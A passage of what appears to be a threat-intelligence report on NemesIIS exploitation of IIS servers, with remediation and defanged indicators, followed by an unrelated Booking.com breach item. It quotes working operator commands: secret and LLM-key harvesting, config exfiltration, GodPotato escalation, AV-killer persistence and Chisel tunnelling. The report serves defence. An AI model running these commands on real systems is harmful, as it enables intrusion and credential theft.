+One operator also fetched a dedicated staging script, machinekey-native-stage.ps1 with a native-fallback parameter, from hxxp://149[.]56[.]17[.]168:8384.
+
+Another never touches a command line. On an Exchange server the operator reads the same key material, including auto-generated keys, through injected page code running inside w3wp.exe. See Exchange OWA machineKey chain under Compiled exploit assemblies.
+
+Secret and API key harvesting (T1552.001, T1552.004)
+
+findstr /si /i /m "connectionString AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY machineKey EncryptionKey DecryptionKey DATABASE_URL" C:\inetpub\wwwroot\*dir /b /s C:\Users\id_rsa C:\Users\id_ed25519 C:\Users\authorized_keys C:\Users\credentials C:\Users\accessKeys.csv C:\Users\*.ppk C:\Users\*.pem C:\Users\*.pfx ...
+
+A time-boxed PowerShell harvester (14 second deadline) dumps environment variables matching KEY, TOKEN, SECRET, PASS, OPENAI, ANTHROPIC, CLAUDE, DEEPSEEK, DASHSCOPE, GEMINI, HUGGING, HF_ and AWS. It then walks web and backup roots to depth 4 for configuration files (web.config, appsettings*.json, .env, wp-config.php), key material (id_rsa, .pfx, .p12, .kdbx, .ppk, .ovpn), backups and databases (.bak, .sql, .mdf, .sqlite) and cryptocurrency wallets (wallet.dat, UTC--*), skipping system folders and node_modules. The explicit targeting of LLM provider keys is notable. A second, chunk-delivered family (h150, s150) enumerates environment variables and the gcloud and AWS CLI profile folders under AppData\Roaming.
+
+Other operators ran scripted batches that read cloud, source-control and Windows credentials directly: .aws\credentials for every user profile and for the SYSTEM profile, .git-credentials, cmdkey /list, applicationHost.config and %APP_POOL_CONFIG%, the framework web.config, and .env, appsettings*.json, secrets.json, *.config.bak and *.config.old files under C:\inetpub. Some also read Kubernetes, Azure CLI and gcloud credential files from the SYSTEM profile.
+
+Some batches go after AI coding assistants and LLM services specifically. They search web roots for Claude/Anthropic session and OAuth tokens (sk-ant-sid, sk-ant-oat, sessionKeyV3, claudeAiOauth), read accessToken and refreshToken from %USERPROFILE%\.claude\.credentials.json, and grep JavaScript, source map and HTML files for API-key prefixes: Google AIza and GOCSPX, OpenAI sk-, Groq gsk_, xAI xai- and OpenRouter sk-or-.
+
+Configuration exfiltration over the command channel (T1005)
+
+One widely used script needs no outbound connection at all: file contents come back in the HTTP response through the harness. It builds its list of roots from fixed paths plus every physicalPath in applicationHost.config, and the Mail Enable and Plesk backup folders show that shared-hosting servers are an explicit target (condensed):
+
+$T=[char]9;$skip=0;$take=40;$M=131072;$d=@()$R=('C:\inetpub\wwwroot;...;'+$env:windir+'\System32\inetsrv\config;C:\Program Files (x86)\Mail Enable\Config;C:\Program Files (x86)\Plesk\MySQL\Backup;C:\inetpub\history') -split ';'if(Test-Path $p){$R+=(Select-String -Path $p -Pattern 'physicalPath="([^"]+)"' -AllMatches).Matches|%{$_.Groups[1].Value}}... ?{($_.Length -le $M) -and ($_.Name -match '(?i)\.(config|json|xml|ini|yml|yaml|udl|inc|php|asa|asax|sql|bak|old|ps1|bat|cmd|publishsettings)$|^(web|app)\.config$|^AUTH\.|\.pubxml|^\.env')}|Select-Object -First 2000$d+=('@@D'+$T+[Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($f.FullName))+$T+[Convert]::ToBase64String($b))[Console]::Out.Write(('@@END'+$T+$skip+$T+$sent+$T+$tot+[char]10))
+
+Files up to 128 KB are returned 40 at a time, and the operator re-sends the script with $skip set to 40, 80 and so on until @@END reports the total. Read errors come back as @@E. The first page also carries SPECIAL:ENV (all environment variables) and SPECIAL:SERVICES (service names, accounts and paths).
+
+Database access (T1005)
+
+On at least one server, operators used credentials taken from application configuration to run sqlcmd against a back-end database. They first counted and sampled rows from each table, then exported every user table to a folder under C:\Windows\Temp with a JSONL manifest, launched as a hidden, detached PowerShell process.
+
+Web shells (T1505.003)
+
+The descriptions below are based on a redacted shell source.
+
+Keyed command shell. Compares a request parameter with a hardcoded key and returns a bare HTTP 404 on mismatch, so unauthenticated probing sees nothing. Takes the command from a query parameter or, if absent, the raw POST body. Dropped under random eight-letter names in the web root.
+
+Header-keyed shell. Authenticates on an X-K request header and reads the command from X-C, falling back to a parameter. Dropped as iisstart.aspx to blend with the default IIS page.
+
+File manager (fm_<hex>.aspx). Browse, edit, upload, rename and delete over HTTP, keyed by a per-drop password. Written to the web root, aspnet_client and .well-known.
+
+FrontPage-style names. _vti_<hex>.aspx under application subfolders, imitating FrontPage Server Extensions artifacts.
+
+Chunk uploader. Resolves the file API by string concatenation, System.Type.GetType("System"+".IO"+".File"), and calls AppendAllText through reflection, avoiding the literal type name. Used to assemble larger shells piece by piece.
+
+Unauthenticated shells. Minimal cmd.exe wrappers, plus a variant that base64-decodes the p parameter and runs it.
+
+Shells are written with [IO.File]::WriteAllBytes from an inline base64 string, or by echoing base64 into a .b64 file, decoding it with certutil -decode and deleting the intermediate file. Another family is pulled with curl -L -o C:\inetpub\wwwroot\Core_v<digits>.aspx.
+
+Privilege escalation (T1134.001, T1068)
+
+Operators check for SeImpersonatePrivilege, which IIS application pool identities hold:
+
+hostname & whoami & whoami /priv | findstr /i "SeImpersonate" & echo ---OS--- & ver
+
+They then use GodPotato (seen as AOC-GodPotato-NET4.exe and gp.exe) to reach SYSTEM. One cluster also wrote a CLSID-to-service lookup table (BITS, ShellHWDetection, wisvc, CscService, AppReadiness, netman and others) to disk, consistent with choosing a DCOM server for potato-style abuse, and ran a recon script that dumps the configuration and security descriptor of the WSusCertServer service and enumerates WSUS binaries.
+
+Operators also tried other SeImpersonate tools: a JuicyPotato-style binary run with a DCOM CLSID (pjp<n>.exe -c {CLSID} -p cmd.exe), PrintSpoofer (pspool.exe), numbered GodPotato builds (pgod<n>.exe) and lpe2019.exe, each writing whoami output to a temp file to confirm SYSTEM. One operator downloaded the public EfsPotato C# source and renamed its namespace, class and banner strings on the host before use. Another used GodPotato to save the SAM and SECURITY registry hives to C:\Windows\Temp.
+
+Before choosing a coercion primitive, one operator checks which RPC named pipes are present:
+
+Get-ChildItem \\.\pipe\ | Where-Object { $_.Name -match 'efsrpc|lsarpc|spoolss|netdfs' } | Select-Object -ExpandProperty Name
+
+A larger modular toolkit combines potato-style escalation with machineKey collection. Its files in C:\Windows\Temp include GoEfsPotato-admin.exe, york-potato.bin, SigmaPotato.bin, deadpotato.bin, PrintNotifyCustom.cs, machinekey-efs.bin, machinekey-spool-*, machinekey-native-* and machinekeys.json, with *-stage.ok and *-stage.err state files. It also deletes its artifacts and then proves the clean-up, recording EXISTS:n or MISSING:n for each file in a log named rdweb-clean-observe:
+
+cmd.exe /d /c echo. > "C:\Windows\Temp\rdweb-clean-observe-<12 hex>-<timestamp>.txt" & if exist "C:\Windows\Temp\york-potato.bin" (echo EXISTS:0>>"...") else (echo MISSING:0>>"...") & if exist "C:\Windows\Temp\machinekey-efs.bin" (echo EXISTS:1>>"...") else (echo MISSING:1>>"...") & ...
+
+Leaving the w3wp process tree (T1047, T1620)
+
+Everything above runs as a child of w3wp.exe, which is where defenders look. Some operators step out of that tree. One tried both Start-Process and WMI process creation. The WMI form would start the payload under WmiPrvSE.exe rather than w3wp.exe:
+
+$r=([wmiclass]'Win32_Process').Create('powershell -NoProfile -WindowStyle Hidden -EncodedCommand <base64>');Write-Output ('RC='+$r.ReturnValue+' PID='+$r.ProcessId)
+
+Another pulls GodPotato from the project's GitHub release page, writes it to disk and loads it reflectively inside powershell.exe, so it never runs as its own process:
+
+$f='C:\Users\Public\' + [guid]::NewGuid().ToString().Substring(0,6) + '.exe'Invoke-WebRequest -Uri 'hxxps://github[.]com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe' -OutFile $f -UseBasicParsing -TimeoutSec 45$asm=[Reflection.Assembly]::Load([byte[]]([IO.File]::ReadAllBytes($f)))$a=[string[]]@('-cmd','powershell -nop -w hidden -enc <base64>')$asm.EntryPoint.Invoke($null, @(,$a))
+
+Defense evasion and persistence (T1562.001, T1547.001, T1053.005)
+
+One chain, delivered as an -EncodedCommand, runs end to end (condensed):
+
+iwr 'hxxps://179[.]43[.]175[.]22[.]nip[.]io/dl/avkiller_2d.zip' -OutFile (Join-Path $d 'a.zip')Expand-Archive ...; Start-Process (Join-Path $d 'zoom.exe') -WindowStyle HiddenStart-Sleep -Seconds 60iwr 'hxxps://179[.]43[.]175[.]22[.]nip[.]io/dl/v8agent.exe' -OutFile 'C:\ProgramData\winsvc.exe'Set-ItemProperty <HKCU and HKLM>\Software\Microsoft\Windows\CurrentVersion\Run -Name WinComponent -Value $f<CommonStartup>\WinComponent.lnk -> $fschtasks /create /tn WinComponent /tr $f /sc onlogon /fschtasks /create /tn WinUpdate /tr $f /sc onstart /ru SYSTEM /rl HIGHEST /fschtasks /create /tn WinWatchdog /tr $f /sc minute /mo 5 /f
+
+The 60 second sleep gives the AV killer time to act before the agent lands. The script reports each step with ARTEX-P5-* status strings (RUN, LNK, DONE, FILE, SIZE, PROC, NET), which carry the name of the ARTEX AI-assisted pentest framework SentinelOne has reported being abused in this campaign, and finishes by checking that the agent is running and has TCP connections. nip.io is a wildcard DNS service that resolves a hostname to the IP embedded in it, which gives the operator a TLS-capable name for a bare IP.
+
+One cluster closes the door behind it. We saw a PowerShell script tagged NEMGUARD staged on compromised servers. It exploits the server from the inside: it requests the flaw on the host's own addresses and, where the exploit still works, sends a second injected page that uses reflection to set the runtime's cached UseLegacyPathHandling switch to false, which closes the exploit route in memory until the application restarts. It re-tests every five minutes, prints a NEMGUARD-HEARTBEAT line and uses the user agent nemesiis-local-guard. We cannot tell whether this is an operator locking out rivals or an unsanctioned attempt at mitigation.
+
+Monetisation (T1496)
+
+Cryptomining appears in several forms: an XMRig build as C:\ProgramData\netsrv.exe; a miner DLL (wdcache.dll) delivered as a gzip and base64 blob and expanded in place; and m63.exe downloaded as zz.exe, followed by a check for a conhost.exe child running from Temp to confirm the miner started.
+
+Discovery, command and control, and lateral movement (T1482, T1049, T1572, T1219, T1041)
+
+echo NM=%COMPUTERNAME% U=%USERDOMAIN% & reg query "HKLM\SYSTEM\CurrentControlSet\Services\Tcpip\Parameters" | findstr /i "domain nv" & nltest /dsgetdc:%USERDOMAIN% & sc query ntds | findstr /i "STATE" & net user /domain >nul 2>&1 && echo DOMQ=OKnetstat -ano -p tcp | findstr LISTENINGnltest /domain_trustsC:\ProgramData\ag834_chisel.exe client 194[.]165[.]16[.]156:18443 R:... (reverse forwards to internal 389, 88, 636, 3268, 445)
+
+The sc query ntds check tells the operator whether the web server is itself a domain controller. The Chisel client exposes LDAP, Kerberos, LDAPS, the global catalog and SMB on the internal network to the operator. Other channels we observed include a PowerShell TcpClient reverse shell (rb.ps1) to 129[.]226[.]91[.]205:8081, a raw TCP reverse shell to 82[.]158[.]201[.]28:4541, AnyDesk from hxxp://185[.]163[.]204[.]100/AnyDeskSetup.exe, a Nim-based agent (FinalNimAgent.exe), and whoami output base64-encoded and POSTed with Invoke-RestMethod to hxxp://164[.]90[.]129[.]155/.
+
+We also saw a relay-style channel. The first command prints NEMESIIS-HIT, fetches boot.ps1.txt from /c2.ashx?op=getbuild with an X-C2-Key header and runs it with -Parent and -Src arguments naming the server it came from. The same path was served from many addresses, which suggests compromised hosts serve the next hop, though we have not recovered the script to confirm it.
+
+A PowerShell implant that calls itself BackHole Beacon v2 disables AMSI, speaks raw HTTP over TcpClient with an XOR routine and carries its own SOCKS5 listener. Its server is the IP that hosts the AnyDesk installer above. One operator also tested an HttpListener on hxxp://+:80/Temporary_Listen_Addresses/, a default HTTP.sys reservation any user can bind, which would let the application pool identity serve its own endpoint on port 80 beside IIS.
+
+Domain triage, local accounts and mass deployment (T1087.002, T1136.001)
+
+Some operators size the domain before any lateral movement. A short script checks the current token for privileged groups and counts directory objects over ADSI (condensed):
+
+$g = (whoami /groups) -join "`n"$da = 'NO'; if ($g -match 'Domain Admins') { $da='YES' }$ea = 'NO'; if ($g -match 'Enterprise Admins') { $ea='YES' }$d=[ADSI]'LDAP://rootDSE'$s=New-Object DirectoryServices.DirectorySearcher('LDAP://'+$d.defaultNamingContext)$s.PageSize=5000$s.Filter='(objectCategory=user)'; $u=$s.FindAll().Count$s.Filter='(objectCategory=computer)'; $c=$s.FindAll().Count"DA=$da"; "EA=$ea"; "USERS=$u"; "COMPUTERS=$c"
+
+The KEY=value output reads like victim scoring: how privileged the foothold is and how large the estate behind it. A script tagged MASSDEPLOY2 wrote one web shell into several sites at once, keeping a backup of any file it replaced (payload removed):
+
+$b=[Convert]::FromBase64String("<web shell>")$r=@("C:\inetpub\wwwroot","C:\Inetpub\vhosts")...$f=Join-Path $p "cache.aspx"if(Test-Path $f){Copy-Item $f "$f.bak-nm" -Force}[IO.File]::WriteAllBytes($f,$b)"OK $p"
+
+We also saw a local administrator account named WsUsUpd created through a batch file, an MSI installed straight from a URL with msiexec /q /i, and execution confirmed out of band with a curl request to a webhook[.]site URL ending in /nemesiis-oob.
+
+What We See: A Threat Landscape Reality
+
+NemesIIS is being actively exploited by numerous independent clusters of threat operators across the entire spectrum of capability. This includes established state-level activity, thorough established RaaS/MaaS/FaaS providers and operators, as well as non-skilled commodity crimeware operations and frameworks. Exploitation of this flaw has already reached commodity level and did so at a rapid pace. That pace and velocity should be viewed as the current norm.
+
+Opportunistic exploitation and monetization of these flaws is trivial and considered low-hanging fruit for enterprising threat actors and operations. Within hours of Microsoft’s public patching of NemesIIS, the criminal ‘underground’ started to socialize targeting data and associated tooling and OSINT data. Within days, ransomware operations had commoditized the flaw.
+
+Who is cashing in
+
+Sellers and brokers: BLACKNET-00 / 'Hacker Godd' ($60 kit, then $100; a US gov-education target; a college camera-server claim), Netbot (596K IIS targets as a service), IRDefacer / LearnExploit (free lab, $1.50 add-on), and Indonesian shell markets (ASPX-only shells on day 2).
+
+Hacktivists: BNCT_1360, HEXSO2-BY ('Microsoft IIS' government defacements), Tegal Cyber Team (IISniper shells), and SuBoXone / AngelicHackerz (a WhatsApp mass-hitter script).
+
+Operators in public reporting: an ARTEX AI-framework user (81 US government servers in 13 h; the DOJ breach), the Autohunt worm (ESET), Mallox and '.sorry' ransomware crews, and TDGate, NukeRAT and FleetAgent operators.
+
+What they deploy
+
+ASPX web shells first. Then XMRig miners, TDGate (stealer and proxy pool), NukeRAT (Go post-exploitation framework), FleetAgent and Havoc C2. Escalation uses potato kits, LSASS dumping and DCSync, and machine-key theft keeps access after patching.
+
+Notable Examples of Tracked Activity in the Wild
+
+Mallox (with Havoc): On day three, they reused a build first seen on November 30, 2026.
+
+'.sorry': On day four, an MSBuild-loaded .NET locker encrypts IIS logs and takes contact over qTox (Huntress).
+
+BlackNet-00 (aka BlackNet RaaS): Openly advertising/selling targeting data for known-exposed hosts. This group focuses on Gov and ICS adjacent to the Infrastructure Destruction Squad. BLACKNET-00 brands itself a ransomware gang, with a .ccbn00 locker and a 'CartelCorp' alliance, but it acts on NemesIIS as a reseller and access broker. We have no evidence that its locker was delivered through the flaw. BlackNet is also heavily targeting Fortinet devices at this time.
+
+Remediation
+
+Everything described in this blog is detected by SentinelOne, either statically or behaviorally. This includes all samples we analyzed, as well as the post-exploitation behavior listed above.
+
+Treat any server showing this activity as compromised. It reflects code execution, not just an attempt.
+
+Patch. Install the December 8 .NET Framework security update listed in Microsoft's advisory for each Windows and .NET Framework combination, then reboot the server (restarting IIS or recycling application pools is not enough), starting with internet-facing IIS servers. Also apply the December 10 out-of-band update for CVE-2026-105519, a separate actively exploited IIS flaw that the NemesIIS patch does not fix. Where patching has to wait, disable ASP.NET on servers that do not need it, restrict access to the server, apply Microsoft's Azure WAF rules, or set Switch.System.IO.UseLegacyPathHandling to false in web.config after testing. That switch works only for .NET Framework 4.x applications, not 2.0 to 3.5 ones, so for those that rely on the other controls, check that urlLinePragmas is not set to true. Microsoft notes that these controls may not stop every exploit variant. Patching does not remove access gained before it.
+
+Rotate the machineKey. Generate new validation and decryption keys on every affected server and every server that shares them (web farms), then invalidate sessions and authentication tickets. Setting explicit keys does not reset registry-backed auto-generated keys, so where an application relies on auto-generated or application-managed keys, use its supported recovery procedure. A stolen key lets the attacker forge ViewState and regain code execution after patching.
+
+Rotate secrets. Assume everything the application pool identity can read is exposed: connection strings, database credentials, cloud and LLM API keys, and certificates or private keys in web roots and user profiles.
+
+Remove web shells. Check web roots, aspnet_client, .well-known and application subfolders for new .aspx files (random eight-letter names, fm_<hex>.aspx, _vti_<hex>.aspx, iisstart.aspx, cache.aspx, Core_v<digits>.aspx), and check Temporary ASP.NET Files for malicious compiled assemblies.
+
+Remove persistence. Delete the WinComponent Run keys and startup shortcut, the WinComponent, WinUpdate and WinWatchdog scheduled tasks, and dropped binaries and sideloading pairs in C:\ProgramData, C:\Users\Public and C:\Windows\Temp.
+
+Treat SYSTEM-level compromise as full compromise. If GodPotato or similar tooling ran, assume the host is fully compromised and consider rebuilding it.
+
+Hunt web and host logs. Search IIS access and HTTPERR logs since December 8 for %E2%80%9C, %E2%80%9D, %EF%BC%82, %E2%80%A8 or %E2%80%A9 in the path, cookieless tokens such as /(X( or /(S(, /.../ or /..%20/ segments, and aspnet_webadmin or WinSxS paths, whatever the response code. On the host, look for unexpected vbc.exe compilation under w3wp.exe and for the execution-harness sentinels above (NEMESIIS-END, NEMESIIS-EXEC, NEMESIIS-HIT, NEMGUARD, ENDNMSS, __NEMESIIS_END__).
+
+Check for lateral movement. Look for tunnelling clients (Chisel), remote access tools (AnyDesk), reverse shells and AD queries from web servers, and review the domain accounts and hosts the server could reach.
+
+Harden. Remove application pool write access to web roots and executable folders, run application pools under least-privilege identities, and restrict egress from web servers to what the application needs.
+
+Indicators of Compromise (IOCs)
+
+The indicators below are defanged.
+
+Network and payload URLs
+
+Indicator
+
+Role
+
+hxxp://45[.]86[.]68[.]64/1.ps1
+
+PowerShell IEX cradle, the most common payload
+
+hxxp://182[.]255[.]88[.]100/install-1.bat
+
+certutil download, run as %TEMP%\i.bat
+
+hxxps://179[.]43[.]175[.]22[.]nip[.]io/dl/avkiller_2d.zip, /dl/v8agent.exe
+
+AV killer (zoom.exe) then agent winsvc.exe with persistence
+
+hxxps://c2[.]179[.]43[.]183[.]154[.]sslip[.]io/dl/nk_fud_a.exe, hxxps://179[.]43[.]183[.]154/dl/nk_fud_multi4.exe
+
+Loader downloads
+
+hxxp://130[.]94[.]109[.]54/x.ps1, hxxp://149[.]104[.]83[.]63/x.ps1
+
+PowerShell scripts saved as .dat
+
+hxxp://132[.]243[.]175[.]158:8008/FinalNimAgent.exe
+
+Nim agent, run as iis2.exe
+
+hxxp://154[.]66[.]106[.]155:8080/msedge.exe
+
+Saved as svchost.exe
+
+hxxp://104[.]233[.]151[.]35/is/psl.exe, libpsl-5.dll, libpsl-5.txt
+
+Suspected DLL sideload set
+
+hxxp://162[.]35[.]108[.]23/runtime.png, agent.png
+
+DLL disguised as PNG, run via rundll32
+
+hxxps://cloud[.]hello-guitar[.]com/apps/richdocumentscode/dlllhost.exe, searcher.aspx
+
+Payload and web shell
+
+hxxp://2[.]56[.]122[.]244/setup_wm.patched.exe, /pwn, /loaded
+
+Download chain
+
+hxxp://206[.]187[.]203[.]9:5210/svchost.exe
+
+Payload
+
+hxxps://kargotakibi[.]org/keyy.txt, /inc.txt
+
+Staged content
+
+hxxp://209[.]99[.]185[.]133:8443/net-loader-v3.ps1
+
+.NET loader script
+
+hxxp://195[.]58[.]140[.]157/JavaLogger.exe
+
+Payload
+
+hxxp://cloudharborr[.]com:8000/form.aspx
+
+Web shell
+
+hxxp://186[.]123[.]145[.]205:81/public.exe
+
+Payload
+
+hxxp://uplservice[.]com/create.exe, hxxp://sendio[.]si/create.exe, /www.exe
+
+Payloads
+
+hxxp://3[.]21[.]38[.]11:88/google/MicrosoftUpdateService.exe
+
+Payload
+
+hxxp://5[.]230[.]251[.]53:8001/filemanager.aspx, /mkf_new.aspx
+
+Web shells
+
+hxxp://70[.]34[.]206[.]199:8000/w.aspx
+
+Web shell drop (Core_v12161.aspx)
+
+hxxps://146[.]70[.]147[.]23:443/download/hello_main.aspx
+
+Web shell
+
+hxxp://38[.]60[.]199[.]128/xmloader_inst_q.b64, /x.ps1, hxxp://79[.]124[.]60[.]210:8099/s.ashx, hxxps://45[.]76[.]236[.]183:8443/udl.exe
+
+Loader, handler and payload
+
+hxxp://2[.]59[.]219[.]38:8151/searcher.aspx, hxxp://196[.]251[.]102[.]210:8080/7DpULZQg4.hta
+
+Web shell and HTA
+
+hxxp://93[.]152[.]211[.]221:8082/PrintSpoofer64.exe, hxxp://xuanmom[.]com/GodPotato_packed_nogate.exe, hxxp://46[.]19[.]138[.]202/efs.cs
+
+Privilege escalation tools
+
+hxxp://149[.]56[.]17[.]168:8384/t/.../machinekey-native-stage.ps1, hxxp://197[.]255[.]224[.]29:8384/t/.../
+
+machineKey and potato staging servers
+
+hxxp://206[.]188[.]197[.]50:8080/chisel.exe, GodPotato-NET4.exe, :9090/gp*.ps1
+
+Tool staging
+
+hxxps://212[.]129[.]4[.]209/c2.ashx
+
+Web shell C2 endpoint
+
+hxxp://194[.]165[.]16[.]156:8160, :8137 (s5a.ps1, ping.txt); Chisel server 194[.]165[.]16[.]156:18443
+
+Staging and tunnel
+
+hxxp://23[.]94[.]28[.]167:8080/ps.exe, /x.txt; hxxp://82[.]41[.]132[.]11/win2.exe
+
+Payloads
+
+hxxp://54[.]207[.]171[.]49:8080/rig.exe, /config.json; hxxps://94[.]183[.]156[.]20[.]sslip[.]io/miner/guard.ps1; hxxps://4399[.]sarl/XMR/ASP.NET.bat
+
+Cryptominer
+
+hxxp://144[.]208[.]127[.]163:58129/softwareupdates.exe, sspicli.dll
+
+Suspected sideload payloads
+
+hxxp://200[.]125[.]32[.]102:8080/m63.exe, hxxp://92[.]44[.]163[.]16:80/m51.exe
+
+Miner payloads
+
+hxxp://185[.]163[.]204[.]100/AnyDeskSetup.exe
+
+AnyDesk remote access install
+
+82[.]158[.]201[.]28:4541
+
+Reverse shell and TCP egress test
+
+129[.]226[.]91[.]205:8081
+
+PowerShell TcpClient reverse shell (rb.ps1)
+
+hxxp://164[.]90[.]129[.]155/
+
+Receives base64-encoded whoami output by POST
+
+tmpfiles[.]org (fucktrap, rexanbyp .ps1/.vbs)
+
+Script hosting
+
+ftalr-45-83-220-211[.]free[.]pinggy[.]net, lxegh-23-234-91-217[.]run[.]pinggy-free[.]link, ngylj-23-234-91-217[.]run[.]pinggy-free[.]link, gwwhz-173-249-252-81[.]free[.]pinggy[.]net
+
+Pinggy tunnel hosts
+
+hxxps://167[.]148[.]181[.]58/n.exe, /lpe2019.exe
+
+Payload run as zsvc.exe; privilege escalation tool
+
+hxxps://files[.]catbox[.]moe/coa1bx.dll
+
+File with a .dll extension, saved and run as C:\Windows\Temp\svchost.exe (shared file host: block the path, not the domain)
+
+hxxps://pomf2[.]lain[.]la/f/
+
+Shared file host for .txt and .bin payloads (block the paths, not the domain)
+
+*.run.pinggy-free[.]link
+
+Shared tunnel service, used as a fallback for FuckTrap.ps1 and FuckTrap.vbs
+
+hxxp://82[.]41[.]132[.]11/Default.txt
+
+Web shell, saved as Default.aspx in the web root
+
+hxxp://151[.]243[.]18[.]14:8000/svchoooosts.exe
+
+Payload
+
+hxxp://83[.]229[.]120[.]114:8999/swt
+
+Payload
+
+hxxps://filebin[.]net/nemesiis2026/
+
+Shared file host for staged .ps1 scripts (block the path, not the domain)
+
+hxxp://170[.]39[.]193[.]185:8000/ssr/Chrome-1.exe
+
+Payload pulled with certutil
+
+hxxp://38[.]22[.]91[.]171:8088/install.bat
+
+certutil download, run as %TEMP%\i.bat
+
+hxxps://t3[.]storage[.]dev/nemesiis-f62f6eb1e096c9ef/bundles/
+
+Encrypted NEMB1 bundle (shared storage host: block the path)
+
+hxxp://130[.]94[.]16[.]173/look/jv7.dat, k8d2x_622.dat, jv622cfg_light.json
+
+Saved as jvld7.exe, jvp.dat and config.json in C:\Windows\Temp
+
+hxxp://vta823e5r15w085x[.]cfd:8082/, :8080/sysinfo.dat; hxxp://206[.]238[.]178[.]71:8080/sysinfo.dat
+
+Payload saved as %TEMP%\si.exe
+
+hxxp://66[.]245[.]221[.]62:8080/ps/
+
+PowerShell IEX cradle with per-target script names
+
+hxxp://45[.]225[.]135[.]18:8081/z.msi
+
+MSI installed with msiexec /q /i
+
+hxxp://89[.]117[.]1[.]18:8080/cb
+
+Saved as %TEMP%\cb.ps1 and run
+
+hxxp://167[.]172[.]148[.]209/35f56b102f.ps1
+
+PowerShell IEX cradle
+
+hxxp://130[.]94[.]92[.]168/test.txt
+
+Egress test
+
+hxxp://185[.]163[.]204[.]100:8443/static/v1/
+
+BackHole Beacon C2
+
+hxxp://150[.]251[.]32[.]82:25506/lc.ps1
+
+PowerShell script, saved as %TEMP%\p.ps1 and run hidden
+
+hxxp://160[.]30[.]136[.]196:8080/chain.ps1
+
+PowerShell IEX cradle
+
+hxxp://94[.]125[.]102[.]9:8989/run.exe
+
+Payload pulled with certutil to C:\Perflogs\run.exe
+
+hxxps://assets[.]static-cdn-delivery[.]org/p/udl.exe
+
+Second host for udl.exe, saved as C:\ProgramData\w\wl.exe
+
+hxxps://38-86-78-97[.]sslip[.]io/nx-<16 hex>/tools/gp.exe
+
+GodPotato, saved as C:\Users\Public\gp.exe
+
+hxxp://46[.]19[.]138[.]202/efsrun.ps1
+
+EfsPotato runner
+
+hxxp://194[.]165[.]16[.]156:8160/r, :18098/ping-<computername>; hxxp://67[.]53[.]65[.]2:18098/ping-<computername>
+
+Execution callbacks
+
+109[.]122[.]254[.]250
+
+Relay host in a chunk-delivered TCP relay script (are4.ps1)
+
+pool[.]xmr[.]pw:4242
+
+Mining pool for an XMRig build
+
+Files and persistence
+
+Indicator
+
+Type
+
+C:\ProgramData\winsvc.exe (also under EdgeUpdate and Users\Public)
+
+Agent payload
+
+%TEMP%\i.bat, C:\Windows\Temp\svchost.exe, iis2.exe, zz.exe
+
+Dropped payloads
+
+C:\Users\Public\Music\AppVShNotify.exe with sspicli.dll, C:\Users\Public\Libraries\runtime.dll
+
+Suspected sideload set
+
+Core_v<digits>.aspx, <word>_<word>_<8 random chars>.aspx, utils_tmp_*.aspx, shell.aspx, wfupl.aspx, fm_<hex>.aspx, _vti_<hex>.aspx, iisstart.aspx, cache.aspx
+
+Web shells in web roots
+
+machinekey-*.ps1/.bin, get-machinekey.exe, GoEfsPotato-admin.exe, york-potato.bin, SigmaPotato.bin, deadpotato.bin
+
+machineKey and potato tooling
+
+Run key value WinComponent; scheduled tasks WinComponent, WinUpdate, WinWatchdog, WinHost, upjob
+
+Persistence
+
+C:\Windows\Temp\nms<6 chars>.txt, %TEMP%\o and %TEMP%\e, markers NEMESIIS-END, NemesIISEND-9c1f, ARTEX-P5-
+
+Toolkit artifacts
+
+bi.exe, winint.exe, zsvc.exe
+
+Agent and payload binaries
+
+pjp<n>.exe, pgod<n>.exe, pspool.exe, lpe2019.exe
+
+Privilege escalation tools
+
+C:\ProgramData\w\wl.exe, pc_stage.log
+
+Payload and its staging log
+
+C:\ProgramData\Microsoft\Windows\Caches\WUHealth\layera.ps1
+
+Script tied to the c2.ashx relay channel
+
+C:\Windows\Temp\mshlpda32.dll, sqhost.exe
+
+Marker file, and a process the lpe2019.exe chain kills and deletes
+
+C:\Windows\Temp\MicrosoftUpdateDaemon.exe, C:\ProgramData\clever.exe, %TEMP%\sv<4 hex>.exe
+
+Dropped payloads
+
+sp.exe, p64.exe, gp9.exe
+
+PrintSpoofer and GodPotato copies
+
+C:\Windows\Temp\S.hiv, E.hiv
+
+Saved SAM and SECURITY hives
+
+sso-status.aspx
+
+Web shell (one-line JScript eval)
+
+NEMGUARD-SYNTAX-OK, NEMGUARD-HEARTBEAT, mutex NEMGUARD-<12 hex>-PREFLIGHT, user agent nemesiis-local-guard
+
+NEMGUARD artifacts
+
+Request headers X-C2-Key, X-Tok, X-NemesIIS
+
+Relay channel, BackHole Beacon and NEMGUARD
+
+### [Booking.com data breach puts customers’ passports and IDs at risk](https://www.malwarebytes.com/blog/data-breaches/2026/12/booking-com-data-breach-puts-customers-passports-and-ids-at-risk)
+2026-12-18 · Malwarebytes Labs
+Evidence: first-party · single source · full text
+
+> An attacker used legitimate verification links issued through one customer’s account, then exploited a vulnerability to access data from “a limited number of other customer...
+
+.kadence-column499751_afb7b7-ba > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column499751_afb7b7-ba > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column499751_afb7b7-ba > .kt-inside-inner-col{flex-direction:column;}.kadence-column499751_afb7b7-ba > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column499751_afb7b7-ba > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column499751_afb7b7-ba > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column499751_afb7b7-ba{position:relative;}@media all and (max-width: 1024px){.kadence-column499751_afb7b7-ba > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column499751_afb7b7-ba > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
+
+In this article
+
+A third-party breach puts Booking.com customers’ passport and ID data at risk
+
+The data could be used for identity fraud and phishing
+
+Watch out for unexpected identity verification or payment requests
+
+In notifications sent to affected customers, Booking.com warns that a breach at an outside identity verification provider may have exposed the documents and photos they submitted to prove who they are.
+
+We’ve previously reported on Booking.com data breaches and how scammers use stolen data to target guests. This latest incident also raises concerns about identity fraud.
+
+What happened
+
+Booking.com says an unauthorized third party may have accessed identity verification information held by an independent provider it uses. The company stresses that its own systems and platforms were not affected. The provider has investigated and contained the incident, and added security measures.
+
+Customers began receiving notices around December 16. A user shared one publicly, and BleepingComputer reported on the incident on December 17.
+
